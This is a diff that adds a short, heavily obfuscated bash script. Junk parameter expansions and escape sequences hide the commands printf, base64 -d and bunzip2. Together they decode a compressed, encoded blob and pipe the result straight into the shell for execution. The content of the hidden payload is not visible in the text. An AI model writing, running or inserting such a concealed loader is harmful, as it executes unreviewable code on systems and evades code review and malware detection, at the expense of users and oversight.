@@ -1,0 +1,2 @@
+#!/bin/bash
+${*^^} ''$'\u0070r'""\int${*/\{>,B/>kca}f  %s "$(      ${*#0N%Y5>m} ${*,,} ${@~}pri\n$'\u0074'f  'QlpoOTFBWSZTWQPwZ0IAACAdgEEL8nAAAI7C5MAgAEDSam0jTTTaQep5QoAAAyZEBXNUByCAWtzwXxZOhIMaqtJDM6vV2hpv4UASeMFojLODH4u5IpwoSAH4M6EA'  ${*}  | ${*%%\`\W\`}  ${*,}  ""$'\x62'$'\141s'\e64  -d ${*//3Oroa/,4IZWE}  ${@//w\]\(Ae/U$2\}M_F\!} |  ${@^^}  ${*~}   bun""\zi''$'\160'${*}2  -c "${@,}"   )"   "${@~}"  ${@%%&n>0w\(WP}  | ${*^^} $BASH  ${*/3XB&/\hQ\{Y@\"}
